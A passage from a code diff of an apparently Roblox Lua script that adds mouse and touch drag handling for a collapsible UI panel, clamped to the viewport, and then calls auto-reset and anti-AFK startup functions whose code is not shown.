+        local p, bp, bs = inp.Position, CollapseBtn.AbsolutePosition, CollapseBtn.AbsoluteSize
+        if p.X >= bp.X and p.X <= bp.X + bs.X and p.Y >= bp.Y and p.Y <= bp.Y + bs.Y then return end
+        dragging, activeInput, dragStart, startPos = true, inp, inp.Position, Panel.Position
+        setCameraDragLock(true)
+    end)
+    UserInputService.InputChanged:Connect(function(inp)
+        if not dragging then return end
+        if inp == activeInput or inp.UserInputType == Enum.UserInputType.MouseMovement or inp.UserInputType == Enum.UserInputType.Touch then
+            local delta = inp.Position - dragStart
+            local vp = Workspace.CurrentCamera and Workspace.CurrentCamera.ViewportSize or Vector2.new(1280, 720)
+            local h = collapsed and BAR_H or PANEL_H
+            Panel.Position = UDim2.fromOffset(
+                math.clamp(startPos.X.Offset + delta.X, 0, math.max(0, vp.X - PANEL_W)),
+                math.clamp(startPos.Y.Offset + delta.Y, 0, math.max(0, vp.Y - h))
+            )
+        end
+    end)
+    UserInputService.InputEnded:Connect(function(inp)
+        if not dragging then return end
+        if inp == activeInput or inp.UserInputType == Enum.UserInputType.MouseButton1 or inp.UserInputType == Enum.UserInputType.Touch then
+            dragging, activeInput = false, nil
+            setCameraDragLock(false)
+        end
+    end)
+end
+
+startAutoReset()
+startAntiAfk()
